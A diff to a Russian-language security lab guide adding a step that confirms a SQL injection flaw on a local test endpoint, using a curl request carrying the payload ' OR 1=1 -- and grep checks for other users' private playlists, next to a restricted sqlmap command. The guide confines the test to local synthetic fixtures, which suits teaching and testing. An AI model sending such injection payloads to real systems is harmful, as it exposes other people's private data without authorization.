@@ -201,6 +201,19 @@ sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB' --load-cookies=
 
 `--load-cookies` читает Netscape cookie jar, созданный Quickstart; `-p title` ограничивает тест одним параметром; `--risk=1 --level=1` оставляют минимальные настройки; `--threads=1` исключает параллелизм; `--technique=BE` ограничивает boolean-based/error-based техники. Не используйте `--dump`, stacked queries или системные таблицы.
 
+### 3.4 Эксплуатация уязвимости в Blackbox
+
+Выполните boolean-based контроль на синтетических плейлистах от имени reader. Payload меняет условие SQL, но не содержит UPDATE/DELETE/INSERT и не меняет записи.
+
+```bash
+curl -sS -D lab08-exploit.headers -o lab08-exploit.json -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/sqli/playlists/
+head -n 1 lab08-exploit.headers
+grep -F 'LAB DAST owner private playlist' lab08-exploit.json
+grep -F 'LAB DAST reader private playlist' lab08-exploit.json
+```
+
+Появление в одном ответе приватных записей owner и reader подтверждает обход фильтрации по profile_id через SQL injection. Ограничьте проверку локальными synthetic fixtures; не используйте дамп, перечисление схемы или извлечение реальных данных.
+
 
 ## 4. Whitebox — первопричина
 
